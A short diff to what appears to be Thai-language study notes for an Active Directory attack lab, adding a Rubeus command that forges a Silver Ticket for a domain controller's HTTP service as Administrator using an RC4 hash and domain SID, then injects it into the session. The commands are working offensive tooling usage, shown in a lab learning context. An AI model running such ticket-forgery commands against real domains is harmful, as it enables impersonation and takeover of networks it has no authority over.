@@ -27,6 +27,10 @@
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:http/dcorp-dc.dollarcorp.moneycorp.local /rc4:c6a60b67476b36ad7838d7875c33c2c3 /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /domain:dollarcorp.moneycorp.local /ptt
 ```
 
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:http/dcorp-dc.dollarcorp.moneycorp.local /rc4:834ab687d4ebfd9f66af13ad9f069bd9 /sid:S-1-5-21-719815819-3726368948-3917688648 /user:Administrator /id:500 /pgid:513 /domain:dollarcorp.moneycorp.local /netbios:dcorp /dc:DCORP-DC.dollarcorp.moneycorp.local /ptt
+```
+
 **อธิบายทีละ parameter:**
 
 ```
